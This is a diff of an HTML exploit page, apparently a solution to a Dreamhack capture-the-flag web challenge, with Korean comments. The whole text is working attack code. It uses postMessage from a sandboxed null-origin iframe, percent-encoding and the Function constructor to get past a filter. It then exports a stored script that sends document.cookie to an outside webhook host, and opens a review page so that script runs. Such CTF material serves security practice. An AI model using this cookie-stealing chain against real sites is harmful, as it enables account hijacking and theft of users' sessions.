@@ -1,37 +1,41 @@
 <!DOCTYPE html>
 <html>
 <body>
-<iframe id="pv" src="http://host3.dreamhack.games:18381/preview"></iframe>
 <script>
+var HOST = "http://host3.dreamhack.games:18381";
 var WEBHOOK = "https://sbpyefa.request.dreamhack.games";
 
-// 2) preview에서 widget name을 받으면 /review로 이동
+// widget name 받으면 /review로 이동
 window.addEventListener('message', function(e) {
   var d = e.data;
   if (typeof d === 'string' && d.endsWith('.js')) {
-    location.href = 'http://CHALLENGE_HOST/review?widget=' + d;
+    location.href = HOST + '/review?widget=' + d;
   }
 });
 
-setTimeout(function() {
-  // preview 안에서 Function 생성자로 실행할 코드
-  var innerJS = 'fetch("/export",{method:"POST",headers:{"X-Card-Token":window.CARD_TOKEN,"Content-Type":"application/javascript"},body:\'fetch("'+WEBHOOK+'?c="+document.cookie)\'}).then(function(r){return r.text()}).then(function(n){parent.postMessage(n,"*")})';
+// preview 안에서 실행할 코드: export 후 widget name을 opener→parent로 전달
+var innerJS = 'fetch("/export",{method:"POST",headers:{"X-Card-Token":window.CARD_TOKEN,"Content-Type":"application/javascript"},body:\'fetch("' + WEBHOOK + '?c="+document.cookie)\'}).then(function(r){return r.text()}).then(function(n){opener.postMessage(n,"*")})';
 
-  // 전체 percent-encode → blocked() 필터 우회
-  var enc = '';
-  for (var i = 0; i < innerJS.length; i++) {
-    enc += '%' + ('0' + innerJS.charCodeAt(i).toString(16)).slice(-2);
-  }
+// percent-encode
+var enc = '';
+for (var i = 0; i < innerJS.length; i++) {
+  enc += '%' + ('0' + innerJS.charCodeAt(i).toString(16)).slice(-2);
+}
 
-  // "".constructor.constructor(unescape('...'))()
-  var formula = '""[unescape(\'%63onstructor\')][unescape(\'%63onstructor\')](unescape(\'' + enc + '\'))()';
+var formula = '""[unescape(\'%63onstructor\')][unescape(\'%63onstructor\')](unescape(\'' + enc + '\'))()';
 
-  // null-origin iframe에서 postMessage → preview가 origin "null"만 수락
-  var s = document.createElement('iframe');
-  s.sandbox = 'allow-scripts';
-  s.srcdoc = '<scr'+'ipt>setTimeout(function(){parent.frames[0].postMessage('+JSON.stringify(formula)+',"*")},500)</scr'+'ipt>';
-  document.body.appendChild(s);
-}, 2000);
+// sandboxed iframe: null origin으로 preview에 postMessage
+// preview에서 온 widget name은 parent(공격페이지)로 relay
+var srcdoc = '<scr' + 'ipt>' +
+  'window.addEventListener("message",function(e){if(typeof e.data==="string"&&e.data.endsWith(".js")){parent.postMessage(e.data,"*")}});' +
+  'var w=window.open("' + HOST + '/preview","prev");' +
+  'setTimeout(function(){w.postMessage(' + JSON.stringify(formula) + ',"*")},2000);' +
+  '</scr' + 'ipt>';
+
+var s = document.createElement('iframe');
+s.sandbox = 'allow-scripts allow-popups allow-popups-to-escape-sandbox';
+s.srcdoc = srcdoc;
+document.body.appendChild(s);
 </script>
 </body>
 </html>
